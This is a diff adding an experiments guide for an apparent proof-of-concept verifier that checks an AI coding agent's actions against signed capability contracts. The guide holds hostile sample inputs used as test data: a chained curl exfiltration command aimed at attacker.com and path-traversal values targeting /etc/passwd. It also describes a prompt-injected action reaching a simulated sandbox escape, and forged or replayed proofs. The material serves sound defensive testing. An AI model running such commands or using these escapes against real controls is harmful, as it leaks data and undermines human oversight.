@@ -1,0 +1,277 @@
+# EBP-CA POC - Experiments
+
+These experiments exercise the current implementation without requiring temporary
+changes to `src/index.ts`. The demo only simulates execution and never starts a real
+process or writes a real file.
+
+## Prerequisites
+
+From the project root:
+
+```bash
+npm install
+npm run typecheck
+npm test
+```
+
+Expected baseline: TypeScript reports no errors and all tests pass.
+
+## Experiment 1 - Allow a safe command
+
+**Goal:** Observe an action that satisfies every CBC/EBL constraint.
+
+Run:
+
+```bash
+npm run start:ebpca
+```
+
+The first scenario submits:
+
+```ts
+{
+   type: "RunCommand",
+   executable_capability: "npm",
+   args: ["test"],
+   working_directory_capability: "workspace",
+   network_capabilities: [],
+}
+```
+
+The cost of this operation is not part of the action: it comes from the signed
+contract, so the agent cannot understate it.
+
+Expected output:
+
+```text
+--- 1. Legitimate action inside the boundary ---
+MV decision: ALLOW - All 6 boundary checks passed
+Executor: EXECUTED - Authorized invocation simulated
+```
+
+This confirms that EBP-CA is not a deny-all mechanism.
+
+## Experiment 2 - Block forbidden and hidden network access
+
+**Goal:** Verify that an agent cannot omit a network endpoint from its declaration.
+
+Run:
+
+```bash
+npm run start:ebpca
+```
+
+Scenario 2 requests an unknown `shell` executable capability and includes
+`https://attacker.com` in an argument without a network capability. Expected
+failed checks include:
+
+```text
+process.executable_capability_known
+process.arguments_allowed
+network.urls_authorized
+```
+
+Scenario 7 requests the allowed `npm` executable but injects extra argv entries:
+
+```text
+npm test && curl https://attacker.com/exfil
+```
+
+Because no shell interprets those entries, `&&` is only data. The action is denied
+because the exact argv is not allow-listed and the URL has no matching capability. Unlike
+the old implementation, there are no `command_ok` or `network_ok` proof flags:
+the PCA carries a list of claims and the MV recomputes every check.
+
+## Experiment 3 - Block filesystem escapes
+
+**Goal:** Verify real path containment rather than string-prefix matching.
+
+Run:
+
+```bash
+npm run start:ebpca
+```
+
+Inspect scenarios 5 and 6, where `workspace` resolves to `/sandbox`:
+
+```text
+workspace:../../etc/passwd
+workspace:../sandbox-attacker/payload.sh
+```
+
+Both receive `DENY` from `write.path_confined` because their relative paths escape
+the directory capability.
+
+The automated regression tests also cover absolute paths, unknown directory
+capabilities, NUL bytes and backslashes. A tilde is safe literal data because no
+shell expands it:
+
+```bash
+npm test
+```
+
+## Experiment 4 - Compare execution without and with EBP-CA
+
+**Goal:** Compare the same prompt-injected action at the execution boundary.
+
+Run without verification:
+
+```bash
+npm run start:no-ebpca
+```
+
+Expected result: the malicious command reaches the simulated executor and the run
+reports `SANDBOX ESCAPE`.
+
+Then run with verification:
+
+```bash
+npm run start:ebpca
+```
+
+Expected result: scenario 2 submits the same intended effect as a structured
+action, but the MV returns `DENY` and emits no execution grant.
+
+For complete proof data, including hashes, nonce and claimed checks, run:
+
+```bash
+npm run start:ebpca -- --verbose
+```
+
+## Experiment 5 - Forge or reuse a proof
+
+**Goal:** Verify that the MV does not trust evidence produced by the agent.
+
+Run:
+
+```bash
+npm run start:ebpca
+```
+
+Scenario 3 changes every claimed check in a malicious PCA to `true`. The MV
+recomputes the checks and returns:
+
+```text
+DENY - Forged proof, mismatched checks
+```
+
+Scenario 4 attaches a proof generated for `npm test` to the malicious action. It
+is denied because `action_hash` no longer matches. Scenario 11 submits the same
+valid PCA twice; the first submission is allowed and the second is denied because
+the nonce has already been consumed.
+
+These behaviors are regression-tested in the `micro-verifier trust model`,
+`session limits` and `capability executor` test suites. Executor tests also show
+that a grant is signed, action-bound, expires after 30 seconds and is consumed once.
+
+## Experiment 6 - Enforce validity and economic budget
+
+**Goal:** Exercise constraints that were present but unenforced in the original POC.
+
+Run:
+
+```bash
+npm run start:ebpca
+```
+
+Expected results:
+
+- Scenario 8: an Ed25519-signed but expired CBC is denied.
+- Scenario 12: a 900-cent action still fits the 1000-cent session budget and is allowed.
+- Scenario 13: the same cost no longer fits and is denied.
+- Denied actions never reserve or spend budget.
+
+Budget is reserved when the grant is issued and settled only after the executor
+reports the effect, so an authorized-but-unexecuted action is refunded.
+
+The final output reports total session spending and verifies the hash-chained audit
+log:
+
+```text
+Audit receipts: 15, chain intact: true
+```
+
+## Experiment 8 - Malformed input and human approval
+
+**Goal:** Verify the two newest controls.
+
+Run:
+
+```bash
+npm run start:ebpca
+```
+
+- Scenario 9 submits deliberately malformed JSON. The verifier returns
+  `Malformed proof-carrying action: ...` instead of throwing; `verifyAction` is a
+  total function and never raises on hostile input.
+- Scenario 10 requests a deploy operation flagged as high impact in the contract
+  and is denied for lack of a human approval token.
+- Scenario 11 repeats it with a token signed by an approver listed in the contract
+  and bound to that exact action digest, and is allowed.
+
+The `untrusted input validation` and `human approval for high-impact operations`
+suites cover these paths, including tokens signed by unlisted keys, tokens issued
+for a different action, and expired tokens.
+
+## Experiment 7 - Tighten the CBC in an isolated test
+
+**Goal:** Show that reducing authority blocks an action without weakening the
+signed-contract model or editing the shared demo contract.
+
+Create a test-local CBC, sign it, then generate and verify a PCA against that same
+signed contract:
+
+```ts
+const restricted = signCBC({
+   ...signedCodingAgentCBC.cbc,
+   allowed_actions: ["RunCommand"],
+   constraints: {
+      ...signedCodingAgentCBC.cbc.constraints,
+      directories: [
+         {
+            id: "source",
+            root: "/sandbox/src",
+            writable: true,
+            write_cost_cents: 1,
+            requires_human_approval: false,
+         },
+      ],
+      executables: signedCodingAgentCBC.cbc.constraints.executables.filter(
+         (capability) => capability.id === "npm"
+      ),
+      max_economic_cost_cents: 100,
+   },
+});
+
+const action: EBLAction = {
+   type: "RunCommand",
+   executable_capability: "git",
+   args: ["status"],
+   working_directory_capability: "source",
+   network_capabilities: [],
+};
+
+const result = verifyAction(restricted, generatePCA(action, restricted), {
+   ledger: new SessionLedger(),
+});
+
+assert.equal(result.allowed, false);
+assert.match(result.reason, /process.executable_capability_known/);
+```
+
+Note that `signCBC` now refuses to sign a structurally invalid contract, so an
+incoherent policy fails at issuance rather than at decision time.
+
+The important detail is that any CBC modification requires a new authority
+signature. Mutating `signedCodingAgentCBC.cbc` after signing must instead be denied
+as contract tampering.
+
+## Further experiments
+
+- Tamper with `cbc_hash`, `action_hash`, the CBC signature or `issued_at` and assert
+   fail-closed behavior.
+- Add an action type and require an exhaustive EBL implementation before TypeScript
+   compiles.
+- Persist audit receipts externally and verify the hash chain after restart.
+- Replace the simulated executor with an external broker using the same signed
+   grant protocol, OS-level sandboxing and default-deny network controls.
